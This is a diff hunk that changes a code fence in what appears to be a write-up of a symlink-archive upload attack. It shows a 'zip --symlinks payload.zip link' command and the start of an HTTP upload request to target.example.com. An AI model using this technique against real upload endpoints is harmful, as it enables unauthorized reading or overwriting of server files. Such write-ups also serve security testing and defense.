@@ -35,7 +35,7 @@ zip --symlinks payload.zip link
 
 ### Step 3: Upload archive to target endpoint
 
-```
+```http
 POST /api/v1/uploads HTTP/1.1
 Host: target.example.com
 Content-Type: multipart/form-data; boundary=----Boundary
